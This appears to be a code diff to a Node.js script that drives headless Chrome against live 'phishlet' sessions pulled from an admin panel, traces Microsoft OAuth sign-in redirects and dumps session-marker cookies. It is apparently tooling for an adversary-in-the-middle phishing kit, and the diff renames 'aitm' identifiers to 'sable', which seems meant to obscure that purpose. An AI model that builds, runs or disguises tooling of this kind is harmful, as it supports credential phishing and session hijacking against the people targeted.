@@ -10,7 +10,7 @@ const CDP = Number(process.env.CDP_PORT || 9660); const sleep = (ms) => new Prom
   console.log('session', s.id, s.phishlet);
   const r = await fetch('https://admin.cloudcrn.live/live/' + encodeURIComponent(s.id), { headers: { authorization: BASIC }, redirect: 'manual' });
   const live = r.headers.get('location');
-  const profile = path.join(os.tmpdir(), 'aitm-di-' + Math.random().toString(36).slice(2, 7));
+  const profile = path.join(os.tmpdir(), 'sable-di-' + Math.random().toString(36).slice(2, 7));
   const chrome = spawn(CHROME, ['--headless=new', '--disable-gpu', '--no-first-run', `--user-data-dir=${profile}`, `--remote-debugging-port=${CDP}`, 'about:blank'], { stdio: 'ignore' });
   const cleanup = () => { try { chrome.kill(); } catch (e) {} try { fs.rmSync(profile, { recursive: true, force: true }); } catch (e) {} };
   let t = null; for (let i = 0; i < 80 && !t; i++) { await sleep(250); try { const l = await (await fetch(`http://127.0.0.1:${CDP}/json/list`)).json(); t = l.find((x) => x.type === 'page'); } catch (e) {} }
@@ -33,6 +33,6 @@ const CDP = Number(process.env.CDP_PORT || 9660); const sleep = (ms) => new Prom
   console.log('--- loadingFailed ---'); fails.slice(0, 20).forEach((f) => console.log('  ', f.slice(0, 140)));
   console.log('--- authorize chain ---');
   rows.filter((x) => /authorize|organizations|consumers|common\/oauth|kmsi|reprocess|discovery|well-known/i.test(x.url)).forEach((x) => console.log(`  ${String(x.status || 'pending').padEnd(7)} ${x.m.padEnd(4)} ${x.url.slice(0, 130)}`));
-  try { const all = (await cmd('Network.getAllCookies')).cookies || []; const aitm = all.filter((c) => /__aitm/.test(c.name)); console.log('--- __aitm cookies ---'); aitm.forEach((c) => console.log('  ', c.name, 'domain=' + (c.domain || '(host)'), 'path=' + c.path, 'len=' + String(c.value).length)); } catch (e) { console.log('cookie dump err', e.message); }
+  try { const all = (await cmd('Network.getAllCookies')).cookies || []; const sable = all.filter((c) => /__sable/.test(c.name)); console.log('--- __sable cookies ---'); sable.forEach((c) => console.log('  ', c.name, 'domain=' + (c.domain || '(host)'), 'path=' + c.path, 'len=' + String(c.value).length)); } catch (e) { console.log('cookie dump err', e.message); }
   ws.close(); cleanup(); process.exit(0);
 })().catch((e) => { console.error('FATAL', e); process.exit(1); });
